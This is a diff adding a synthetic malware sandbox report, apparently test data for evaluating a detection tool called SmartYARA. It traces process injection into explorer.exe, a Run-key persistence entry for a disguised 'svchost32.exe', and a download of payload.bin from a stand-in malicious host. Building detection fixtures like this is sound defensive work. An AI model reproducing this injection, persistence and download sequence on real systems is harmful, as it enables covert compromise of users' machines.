@@ -1,0 +1,18 @@
+Sandbox behaviour report (synthetic sample for SmartYARA evaluation)
+Sample: updater_loader.exe   SHA-256: (synthetic)
+
+[process]
+  updater_loader.exe started from C:\Users\Public\svchost32.exe
+  OpenProcess(PROCESS_ALL_ACCESS) on explorer.exe (pid 4120)
+  VirtualAllocEx 0x40000 bytes PAGE_EXECUTE_READWRITE in explorer.exe
+  WriteProcessMemory 0x3A200 bytes into explorer.exe
+  CreateRemoteThread start address 0x7FF6A0010000 in explorer.exe
+  CreateProcessA "C:\Users\Public\svchost32.exe -k netsvcs"
+
+[persistence]
+  RegSetValueExA HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run\updater
+    = "C:\Users\Public\svchost32.exe"
+
+[network]
+  GET http://malicious-update.top/payload.bin
+  connect 192.168.56.101:443
